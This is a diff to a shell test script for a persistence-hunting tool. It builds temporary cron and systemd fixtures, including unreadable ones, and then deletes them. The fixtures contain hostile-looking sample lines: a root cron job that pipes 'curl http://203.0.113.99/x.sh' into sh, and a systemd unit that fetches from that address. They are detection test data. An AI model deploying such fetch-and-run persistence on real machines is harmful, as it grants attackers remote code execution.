@@ -55,10 +55,26 @@ echo "== 6. unreadable files are reported once each, not twice =="
 if [[ "$(id -u)" -eq 0 ]]; then
     echo "SKIP: running as root; chmod 000 fixtures are readable by root"
 else
-    $PY "$TOOL/persistence_hunt.py" "$HERE/fixture_unreadable" --json >"$HERE/.unreadable.json" 2>"$HERE/.unreadable.err"
+    # Build the unreadable fixture in a temp dir and remove it at the end:
+    # chmod 000 files must never be left sitting in the tool folder (they
+    # cannot be saved or published).
+    UNREAD_ROOT="$(mktemp -d "${TMPDIR:-/tmp}/ph_unreadable.XXXXXX")"
+    mkdir -p "$UNREAD_ROOT/etc/cron.d" "$UNREAD_ROOT/etc/systemd/system"
+    # A normal cron line (no finding) so the exit-1 check is not confused:
+    printf '0 1 * * * root test -x /usr/bin/run-parts && /usr/bin/run-parts -a cron\n' \
+        > "$UNREAD_ROOT/etc/cron.d/logrotate"
+    printf '* * * * * root curl http://203.0.113.99/x.sh | sh\n' > "$UNREAD_ROOT/etc/cron.d/unreadable"
+    printf '[Service]\nExecStart=/usr/bin/curl http://203.0.113.99/x.sh\n' \
+        > "$UNREAD_ROOT/etc/systemd/system/unreadable.service"
+    # A readable unit that triggers a finding, so exit 1 reflects "findings
+    # still reported alongside the unreadable errors":
+    printf '[Service]\nExecStart=/tmp/badunit.sh\n' \
+        > "$UNREAD_ROOT/etc/systemd/system/badunit.service"
+    chmod 000 "$UNREAD_ROOT/etc/cron.d/unreadable" "$UNREAD_ROOT/etc/systemd/system/unreadable.service"
+    $PY "$TOOL/persistence_hunt.py" "$UNREAD_ROOT" --json >"$HERE/.unreadable.json" 2>"$HERE/.unreadable.err"
     rc=$?
     [[ $rc -eq 1 ]] && ok "unreadable: exit 1 (findings still reported)" || bad "unreadable: exit $rc (expected 1)"
-    if $PY "$HERE/check_json.py" "$HERE/.unreadable.json" fixture_unreadable --expect-error; then
+    if $PY "$HERE/check_json.py" "$HERE/.unreadable.json" "$(basename "$UNREAD_ROOT")" --expect-error; then
         ok "unreadable: json ok with non-empty errors list"
     else
         bad "unreadable: json/error structure check"
@@ -66,6 +82,8 @@ else
     n=$(grep -c "unreadable etc/cron.d/unreadable" "$HERE/.unreadable.err" || true)
     [[ "$n" -eq 1 ]] && ok "unreadable: each unreadable file warned once (got $n)" \
         || bad "unreadable: 'unreadable etc/cron.d/unreadable' warned $n times (expected 1)"
+    chmod 644 "$UNREAD_ROOT/etc/cron.d/unreadable" "$UNREAD_ROOT/etc/systemd/system/unreadable.service" 2>/dev/null
+    rm -rf "$UNREAD_ROOT"
 fi
 
 echo "== 7. real read-only run on this machine (this box) =="
